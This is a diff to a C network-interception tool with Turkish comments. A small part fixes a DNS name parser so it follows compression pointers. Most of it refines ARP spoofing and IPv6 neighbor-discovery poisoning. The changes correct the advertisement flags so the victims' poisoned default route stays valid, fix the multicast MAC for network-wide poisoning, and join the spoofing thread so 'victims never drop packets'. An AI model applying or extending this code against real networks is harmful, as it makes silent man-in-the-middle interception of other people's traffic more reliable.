@@ -1878,29 +1878,39 @@ const char *ip_proto_name(int proto) {
     }
 }
 
-/* DNS name parser (basit, pointer takip eder) */
+/* DNS name parser (RFC 1035: follows 0xC0 compression pointers with loop guard) */
 static int parse_dns_name(char *out, int out_len, const u_char *data, int off, int max_off) {
     int pos = 0;
     int first = 1;
+    int ret_off = off;
+    int jumped = 0;
+    int jumps = 0;
     while (off < max_off && pos < out_len - 1) {
         int len = data[off++];
-        if (len == 0) break;
-        if (len & 0xC0) {
-            /* Pointer — compressed name, skip */
-            off++;
+        if (len == 0) {
+            if (!jumped) ret_off = off;
             break;
         }
-        if (!first) out[pos++] = '.';
+        if ((len & 0xC0) == 0xC0) {
+            if (off >= max_off) { if (!jumped) ret_off = off; break; }
+            int ptr = ((len & 0x3F) << 8) | data[off++];
+            if (!jumped) { ret_off = off; jumped = 1; }
+            if (ptr >= max_off || ++jumps > 8) break;
+            off = ptr;
+            continue;
+        }
+        if (!first && pos < out_len - 1) out[pos++] = '.';
         first = 0;
-        if (off + len > max_off) break;
+        if (off + len > max_off) { if (!jumped) ret_off = max_off; break; }
         for (int i = 0; i < len && pos < out_len - 1; i++) {
-            char c = data[off + i];
+            char c = (char)data[off + i];
             out[pos++] = (c >= 32 && c <= 126) ? c : '.';
         }
         off += len;
+        if (!jumped) ret_off = off;
     }
     out[pos] = '\0';
-    return off;
+    return ret_off;
 }
 
 /* ==================================================================
@@ -4437,26 +4447,26 @@ static void ndp_poison_cycle(int raw_fd, const char *iface) {
         if (g_target_mac_valid) {
             char tgt6[INET6_ADDRSTRLEN];
             if (mac_to_linklocal(g_target_mac, tgt6, sizeof(tgt6)) == 0) {
-                /* Hedefe: "gateway'in link-local'i benim" */
+                /* Hedefe: "gateway'in link-local'i benim" (R=1 | O=1 per RFC 4861 so default route stays valid) */
                 ndp_send_na(raw_fd, iface, g_my_mac, g_gateway_v6,
-                            g_target_mac, tgt6, 0x20000000);
-                /* Gateway'e: "hedefin link-local'i benim" */
+                            g_target_mac, tgt6, 0xA0000000u);
+                /* Gateway'e: "hedefin link-local'i benim" (O=1) */
                 ndp_send_na(raw_fd, iface, g_my_mac, tgt6,
-                            g_gateway_v6_mac, g_gateway_v6, 0x20000000);
+                            g_gateway_v6_mac, g_gateway_v6, 0x20000000u);
             }
         }
     } else {
-        /* Tum ag modu: all-nodes NA + her hedefe ozel NA */
-        unsigned char bcast_mac[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
+        /* Tum ag modu: all-nodes multicast NA MUST have S=0, and gateway NA needs R=1|O=1 (0xA0000000) */
+        unsigned char bcast_mac[6] = {0x33, 0x33, 0x00, 0x00, 0x00, 0x01};
         ndp_send_na(raw_fd, iface, g_my_mac, g_gateway_v6,
-                    bcast_mac, "ff02::1", 0x60000000);
+                    bcast_mac, "ff02::1", 0xA0000000u);
         for (int i = 0; i < g_spoof_target_count; i++) {
             SpoofTarget *t = &g_spoof_targets[i];
             if (!t->mac_valid || !t->ip[0]) continue;
             char tgt6[INET6_ADDRSTRLEN];
             if (mac_to_linklocal(t->mac, tgt6, sizeof(tgt6)) != 0) continue;
             ndp_send_na(raw_fd, iface, g_my_mac, g_gateway_v6,
-                        t->mac, tgt6, 0x20000000);
+                        t->mac, tgt6, 0xA0000000u);
         }
     }
     platform_mutex_unlock(&g_spoof_lock);
@@ -4490,6 +4500,8 @@ static void spoof_lock_ensure_init(void) {
         g_spoof_lock_init = 1;
     }
 }
+
+static _Atomic int g_arp_thread_joinable = 0;
 
 void arp_spoof_start(const char *target_ip, const char *gateway_ip, const char *iface) {
     if (demo_is_active()) {
@@ -4525,8 +4537,10 @@ void arp_spoof_start(const char *target_ip, const char *gateway_ip, const char *
     }
 
     g_arp_spoof_running = 1;
-    platform_thread_create(&g_arp_thread, arp_spoof_loop, NULL);
-    platform_thread_detach(g_arp_thread);
+    if (platform_thread_create(&g_arp_thread, arp_spoof_loop, NULL) == 0)
+        g_arp_thread_joinable = 1;
+    else
+        g_arp_spoof_running = 0;
 }
 
 /* Tum agi dinleme: hedef listesi arp_spoof_sync_targets ile beslenir */
@@ -4563,8 +4577,10 @@ void arp_spoof_start_all(const char *gateway_ip, const char *iface) {
     }
 
     g_arp_spoof_running = 1;
-    platform_thread_create(&g_arp_thread, arp_spoof_loop, NULL);
-    platform_thread_detach(g_arp_thread);
+    if (platform_thread_create(&g_arp_thread, arp_spoof_loop, NULL) == 0)
+        g_arp_thread_joinable = 1;
+    else
+        g_arp_spoof_running = 0;
     fprintf(stderr, "[ARP_SPOOF] Tum ag izleme modu baslatildi (iface=%s)\n", iface);
 }
 
@@ -4784,9 +4800,13 @@ void arp_spoof_stop(void) {
     spoof_signal_restore();
     g_in_signal_restore = 0;
 
-    /* Thread'in temizlik ve son restorasyonu tamamlamasi icin bekle */
-    for (int i = 0; i < 200 && g_spoof_thread_alive; i++)
-        platform_sleep_ms(10);
+    /* Join arp_spoof_loop cleanly before disabling ip_forward so victims never drop packets */
+    if (atomic_exchange(&g_arp_thread_joinable, 0)) {
+        platform_thread_join(g_arp_thread);
+    } else {
+        for (int i = 0; i < 200 && g_spoof_thread_alive; i++)
+            platform_sleep_ms(10);
+    }
 
     /* IP forwarding'i eski haline getir (IPv6 dahil) */
     disable_ip_forward();
